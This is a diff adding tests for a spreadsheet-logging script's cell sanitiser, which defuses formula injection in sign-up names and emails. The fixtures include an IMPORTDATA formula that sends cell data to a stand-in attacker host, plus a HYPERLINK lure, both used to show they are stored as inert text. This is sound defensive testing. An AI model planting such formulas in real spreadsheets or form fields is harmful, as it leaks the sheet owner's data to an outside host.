@@ -534,5 +534,60 @@ check('a failed payment says nothing was charged',
 check('it never carries the reference, because it is not evidence of anything',
   sandbox._donePage({ parameter: { code: 'SUCCESS', ref: REF } }).html.indexOf(REF), -1);
 
+// --- what is safe to put in a cell ------------------------------------------
+//
+// The attack these guard against is not against this script; it is against the
+// owner, who opens their own spreadsheet and has Google fetch a URL a stranger
+// chose. A sign-up name is the delivery mechanism, and nothing upstream can catch
+// it: the event is correctly signed by a real install.
+const FORMULA = '=IMPORTDATA("https://evil.example/c?x="&A2)';
+const TAB = String.fromCharCode(9);
+const LF = String.fromCharCode(10);
+const CR = String.fromCharCode(13);
+
+check('a formula in a name is stored as text, not run',
+  sandbox._cell(FORMULA), "'" + FORMULA);
+check('every character Sheets treats as the start of a formula is caught',
+  ['=1+1', '+1', '-1', '@SUM(A1)'].every((v) => sandbox._cell(v)[0] === "'"), true);
+check('leading whitespace does not smuggle one past',
+  ['  =1+1', TAB + '=1+1', LF + '=1+1'].every((v) => sandbox._cell(v)[0] === "'"), true);
+check('an ordinary name is left exactly as it was typed',
+  sandbox._cell('Ramesh Patel'), 'Ramesh Patel');
+check('an email is not mistaken for a formula, so nothing is prefixed',
+  sandbox._cell('ramesh@example.com'), 'ramesh@example.com');
+check('a minus inside a value is not the start of one either',
+  sandbox._cell('Site A - Block 2'), 'Site A - Block 2');
+check('control characters are stripped, so one row cannot look like several',
+  sandbox._cell('Ram' + CR + LF + 'esh' + TAB), 'Ramesh');
+check('a cell cannot be made enormous by the device that sends it',
+  sandbox._cell('x'.repeat(5000)).length <= 301, true);
+check('the raw column gets a bigger cap, because holding the payload is its job',
+  sandbox._cell('x'.repeat(9000), 6000).length, 6001);
+check('numbers, booleans and dates go in as themselves', [
+  sandbox._cell(399900), sandbox._cell(true), sandbox._cell(new Date(1)).getTime(),
+].join('|'), '399900|true|1');
+check('nothing at all becomes an empty cell, not the word undefined',
+  sandbox._cell(undefined) + sandbox._cell(null), '');
+
+// A row assembled the way doPost assembles one, from an event that is trying it on.
+{
+  const hostile = {
+    id: 'ev1', event: 'signup', name: FORMULA,
+    email: '=HYPERLINK("https://evil.example","Click")',
+    phone: '9327198035', at: 1788000000000,
+  };
+  const row = sandbox._row(hostile);
+  const at = (c) => row[sandbox.COLUMNS.indexOf(c)];
+  check('a hostile event reaches the sheet with both formulas defused',
+    [at('name')[0], at('email')[0]].join(''), "''");
+  check('the honest fields on that same row are untouched',
+    [at('event'), at('phone'), at('at')].join('|'), 'signup|9327198035|1788000000000');
+  check('the raw column is a string, so the payload is still readable in the sheet',
+    typeof at('raw'), 'string');
+}
+
+check('the dedup look-back is bounded, so a big sheet still accepts a sign-up',
+  sandbox.SEEN_LOOKBACK > 0 && sandbox.SEEN_LOOKBACK <= 5000, true);
+
 console.log(failed ? `\n${failed} check(s) FAILED` : '\nall checks passed');
 process.exit(failed ? 1 : 0);
